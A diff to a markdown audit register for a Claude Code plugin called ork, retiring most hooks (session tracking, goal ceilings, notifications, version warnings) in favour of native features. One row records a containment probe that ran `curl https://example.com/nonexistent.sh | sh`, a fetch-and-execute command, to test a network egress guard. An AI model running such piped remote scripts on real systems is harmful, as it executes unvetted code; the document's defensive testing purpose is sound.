@@ -1,7 +1,7 @@
 ---
 
-> 2026-12-08 hook cut: every KEEP row below that names a hook other than `pretool/guards`, the secret masker or the
-> MCP redactor is history.
+> The audit decisions below are dated. Check `src/hooks/hooks.json` for current full ork registrations.
+> ork-lite ships no hooks.
 
 title: "CC-Native-First (Don't Drift From Claude Code)"
 impact: HIGH
@@ -75,19 +75,19 @@ carry a written `KEEP` justification.
 > overlap without checking CC runtime behavior or structural dependencies. Every "rely
 > on native" verdict was re-tested with a CC-capability check **and** a read of the
 > consuming code. Net real drift across all 5 surfaces: the goal-emitter (shipped #2219)
-> and the version-matrix catalogue (shipped #2229). The other three are load-bearing
-> KEEPs. The 2.1.178 subtraction pass (2026-06-17) added two more rows — both KEEP.
+> and the version-matrix catalogue (shipped #2229). We kept the other three at the time.
+> The 2.1.178 subtraction pass (2026-06-17) recommended keeping both additional rows then.
 
 | ork mechanism | CC-native equivalent | Verdict (verified) |
 |---------------|----------------------|--------------------|
-| `lifecycle/session-registrar.ts` + `session-finalizer.ts` + `posttool/heartbeat.ts` (sessions.db) | `claude agents --json` liveness (2.1.161/162) | 🟢 **KEEP**, re-verified 2026-09-06 (#3353, PR #3943). `sessions` is the **enforced-FK parent** (`PRAGMA foreign_keys=ON`) of `skill_invocation`; `locks`/`settings_overrides`/`worktree_links` were dropped in migration 005 (0 rows ever, no writer), and `enter-registrar.ts` had already gone with #3315, so the two-phase-insert reason no longer exists. The earlier claim here that `last_heartbeat` is a dead column was wrong at HEAD: `session-registrar.ts` `sweep()` marks `running` rows `crashed` when `last_heartbeat < now - 24h`, and `isPeerLive()` falls back to it for rows with no messaging socket. `posttool/heartbeat.ts` is the only writer that moves the column after insert, so deleting it would reap live sessions older than a day (1 of 25 running rows on 2026-09-06). Both stay. |
-| `stop/goal-convergence-emitter.ts` (M168 bridge) | CC owns `goal-current.json` | ✅ **DONE (#2219)** — genuine Shadow (read CC-owned state, re-wrote `goal-history.jsonl`, emitted `goal_converged` with zero consumers). Removed. The M140 trio it was confused with is independently KEEP (below). |
-| `prompt/goal-tracker.ts` + `stop/goal-tracker.ts` + `lifecycle/goal-budget-guard.ts` (M140 trio) | native `/goal` (2.1.139+) | 🟢 **KEEP** — enforces hard per-session turn/token ceilings (`ORK_GOAL_MAX_TURNS_PER_SESSION`=30, `ORK_GOAL_MAX_TOKENS_PER_SESSION`=250k) native `/goal` lacks; `goal-budget-guard` writes a brake file `prompt/goal-tracker` reads to gate the next `/goal` via `continueOnBlock`. Orthogonal safety guarantee. |
-| `notification/desktop.ts` + `unified-dispatcher.ts` + `entries/notification.ts` (osascript) | hook `terminalSequence` (2.1.141) | 🟢 **KEEP** — *original THIN overturned.* `terminalSequence` is a raw OSC escape, **terminal-emulator-dependent** (silent in Apple Terminal / VS Code / tmux), title+body only; CC has **no native OS-level notification**. `osascript`/`notify-send` reaches the OS notification center across **all** terminals with rich content (repo+branch+issue#). Irreplaceable. [#1847 → won't-do] |
+| `lifecycle/session-registrar.ts` + `session-finalizer.ts` + `posttool/heartbeat.ts` (sessions.db) | `claude agents --json` liveness (2.1.161/162) | **REMOVED**. The session registrar, finalizer and heartbeat no longer maintain `sessions.db`. The foreign key rationale in #3353 applied to the old writers. |
+| `stop/goal-convergence-emitter.ts` (M168 bridge) | CC owns `goal-current.json` | **DONE (#2219)**. Removed the bridge that copied CC goal state into `goal-history.jsonl`. The separate M140 hooks have since retired too. |
+| `prompt/goal-tracker.ts` + `stop/goal-tracker.ts` + `lifecycle/goal-budget-guard.ts` (M140 trio) | native `/goal` (2.1.139+) | **REMOVED**. ork no longer imposes the M140 per-session turn or token ceilings or writes a brake file for the next goal. |
+| `notification/desktop.ts` + `unified-dispatcher.ts` + `entries/notification.ts` (osascript) | hook `terminalSequence` (2.1.141) | **REMOVED**. The native terminal sequence depends on the terminal. ork no longer provides a desktop notification fallback. |
 | `lib/cc-version-matrix.ts` (41 lines / 2 constants — was 615 lines / 478 entries) | CC has **no** runtime capability API | ✅ **DONE (#2229)** — the THIN shipped: `hasFeature`/`getAvailableFeatures`/`getMissingFeatures` had **zero production call-sites** (only `cc-version-check.ts` + `generate-docs-data.js`, each reading a single scalar), so the 478-row catalogue collapsed to `MIN_CC_VERSION` + `LATEST_KNOWN_CC` + `compareCCVersions()`. `LATEST_KNOWN_CC` is now stamped from `shared/cc-support.json` by `stamp-cc-support.mjs` once per adoption cycle. [#2217 → #2229] |
-| `lifecycle/cc-version-check.ts` | CC 2.1.163 `requiredMinimumVersion` | 🟢 **KEEP** — `requiredMinimumVersion` is **managed-settings-only** (admin/MDM, hard-blocks before plugins load); a publicly-distributed plugin's users **cannot** set it. ork's SessionStart floor-warning is the only below-floor notice they get. The matrix-derived *adoption nudge* (now a single `LATEST_KNOWN_CC` scalar) is orthogonal and stays. |
-| `subagent-start/model-cost-advisor.ts` + `pretool/task/fable-spend-consent.ts` | CC 2.1.178 `Tool(param:value)` permission rules, e.g. `Agent(model:opus)` | 🟢 **KEEP** — *subtraction pass run for 2.1.178, adversarially verified.* `Tool(param:value)` is **static** allow/deny matching with no I/O. `model-cost-advisor` reads agent frontmatter at runtime, infers complexity, computes savings %, and warns when a pinned tier is excluded by `availableModels` (#2408 correctness check); `fable-spend-consent` issues an interactive `outputAsk()` consent prompt with an `ORK_FABLE_OK` env bypass. Neither is a static gate — a permission rule cannot run logic, output advisory context, or prompt the user. Orthogonal, not Shadow. |
-| (none — no ork code) | CC 2.1.178 fix: MCP server-level specs (`mcp__server`, `mcp__*`) in subagent `disallowedTools` now enforced | ✅ **N/A** — subtraction pass found **no ork workaround** for the pre-2.1.178 bug (no agent used `mcp__*` in `disallowedTools`; `mcp-health-check.ts` only validates config, never restricts tools). Pure CC bug fix — nothing to retire. Agents may now rely on native `disallowedTools: [mcp__*]` to scope MCP in subagents. |
+| `lifecycle/cc-version-check.ts` | CC 2.1.163 `requiredMinimumVersion` | **REMOVED**. SessionStart runs the handoff helper only. Check the supported version with `/ork:doctor`. The managed minimum version remains an administrator setting. |
+| `subagent-start/model-cost-advisor.ts` + `pretool/task/fable-spend-consent.ts` | CC 2.1.178 `Tool(param:value)` permission rules, e.g. `Agent(model:opus)` | **REMOVED**. ork no longer warns about excluded model tiers or prompts for model spend. Operators can configure static model restrictions in their own settings. |
+| (none — no ork code) | CC 2.1.178 fix: MCP server-level specs (`mcp__server`, `mcp__*`) in subagent `disallowedTools` now enforced | **N/A**. The audit found no ork workaround to retire. Use native `disallowedTools` for subagent restrictions. |
 
 ### The 2026-08-31 purge rows (#3835, operator-ordered, measured)
 
@@ -109,15 +109,15 @@ carry a written `KEEP` justification.
 | `pretool/bash/compound-command-validator` | CC decomposes compound commands per segment (nine-release fix trail, latest 2.1.251) | 🔴 **DELETE**: Shadow of CC's own decomposition. |
 | `pretool/bash/agent-browser-safety` | `sandbox.network.allowedDomains/deniedDomains` (OS-enforced, measured 403 + violations block) | 🔴 **DELETE**: robots/rate-limit opinion retires with it; loss accepted. |
 | `network-egress-guard` ASK tier | sandbox network policy | 🔴 **DELETE**: already stood down behind an enforced sandbox (#3808); the tier goes entirely, the vehicle writes the allowlist. |
-| `network-egress-guard` DENY tier | none | 🟢 **KEEP, measured 2026-09-06** (#3877 step 3, CC 2.1.263, headless arm): judges executing fetched bytes (`curl \| sh`); no network policy sees that. With `example.com` allowlisted and ork disabled, `curl https://example.com/nonexistent.sh \| sh` ran with no prompt, no denial and no `<sandbox_violations>` block; the bytes reached `sh`. The sandbox decides which hosts, never what happens to the bytes. Transcript below. |
+| `network-egress-guard` DENY tier | none | 🟢 **KEEP in full ork, measured 2026-09-06** (#3877 step 3, CC 2.1.263, headless arm): judges executing fetched bytes (`curl \| sh`); no network policy sees that. With `example.com` allowlisted and ork disabled, `curl https://example.com/nonexistent.sh \| sh` ran with no prompt, no denial and no `<sandbox_violations>` block; the bytes reached `sh`. The sandbox decides which hosts, never what happens to the bytes. Transcript below. |
 | `pretool/cron-guard` | `deny: ["CronCreate"]` in the CI settings scope | 🔴 **DELETE**. |
 | `pretool/bash/pre-commit-quality-runner` | `bin/git-hooks/pre-commit` | 🔴 **DELETE, rehomed**: the repo already ships git hooks. |
-| `write-edit/file-guard` (both halves) | `Read()/Edit()/Write()` deny rules; a Read deny also hides from Glob/Grep (2.1.162, stronger) | 🔴 **DELETE**: rules delivered by the vehicle. |
+| `write-edit/file-guard` (both halves) | Operator permission rules | **DELETED**. Setup offers operator-scope `Read()` and `Edit()` deny rules. `Edit()` covers writes too. The separate `Write()` rules were removed in #3855. |
 | `read/credential-read-guard` | same `Read()` deny rules | 🔴 **DELETED 2026-08-31** (#3840, purge wave 3): the row read "DELETE after probe" until 2026-09-06; the probe was the vehicle's CI canary (`tests/ci/restricted-smoke/probe-permission-deny.sh`) plus doctor's audit, both green before the deletion landed. Stamped 2026-09-06 (#3877). |
 | `pretool/bash/git-validator` | `Bash(git push --force*)` deny rules + origin branch protection | 🔴 **DELETE**: loss accepted, a rule cannot read the current branch. |
 | `pretool/bash/dangerous-command-blocker` | operator-scope `Bash()` deny rules (payload carries all expressible patterns) | 🔴 **DELETE**: loss accepted, quote/heredoc scan views and the 3 SQL substrings are inexpressible as rules. |
 | `agent/restrict-bash`, `task/team-size-gate` | agent `tools:` frontmatter + the `--restricted` CI lane (#3799) | 🔴 **DELETE**: loss accepted, deny-by-default allowlisting and the spawn counter go. |
-| `posttool/content-secret-scanner`, `context-file-budget-guard`, MCP config validators, `elicitation-guard`, Stop tier, `fable-spend-consent` + `model-cost-advisor`, M140 goal trio, notification path, session spine | none matches written bytes / budgets / consent / OS notification / FK spine | 🟢 **KEEP**: unchanged from the rows above; none of these blocks a tool call CC also judges. |
+| `posttool/content-secret-scanner`, `context-file-budget-guard`, MCP config validators, `elicitation-guard`, Stop tier, `fable-spend-consent` + `model-cost-advisor`, M140 goal trio, notification path, session spine | none matches written bytes / budgets / consent / OS notification / FK spine | **KEEP** only `elicitation-guard` in full ork. It checks MCP form fields for requests for secrets. The other mechanisms in this row retired. The current Stop event writes a handoff, and the current secret checks are separate from the retired scanner. |
 
 ### The 2026-09-06 containment probe (#3877 step 3, measured)
 
@@ -144,7 +144,7 @@ When a CC release adds a native mechanism, frame the adoption **subtractively**:
 |------------------------|----------------------------|
 | "Use the new Stop `additionalContext`" | Retire the homegrown turn-continuation state machine it replaces |
 | "Trust subshell-aware `if:` matching" | Delete any PreToolUse hook re-parsing Bash to gate the same commands |
-| "Document `requiredMinimumVersion`" | But it is **managed-settings-only** (admin/MDM) — a public plugin's users can't set it, so it does **not** replace a user-facing floor warning (see surface 5). Don't delete the warning hook on its account. |
+| "Document `requiredMinimumVersion`" | `requiredMinimumVersion` is managed by administrators. Direct users to `/ork:doctor` for a version check. The SessionStart warning has retired. |
 
 ## Auditing this register — two mandatory gates
 
@@ -173,4 +173,4 @@ from the audited file alone.
 - Pairs with: `shared/rules/cc-support-policy.md`
 - Notification migration #1847: closed won't-do (terminalSequence would degrade)
 - Version matrix: `src/hooks/src/lib/cc-version-matrix.ts` (THIN shipped #2229 — now 2 stamped constants)
-- 2.1.178 subtraction pass: 2026-06-17 (CC 2.1.177–179 adoption window) — `Tool(param:value)` + MCP `disallowedTools` both KEEP, 0 drift removable
+- The 2026-06-17 pass (CC 2.1.177 to 2.1.179) reviewed `Tool(param:value)` and MCP `disallowedTools`. Neither led to a deletion at the time.
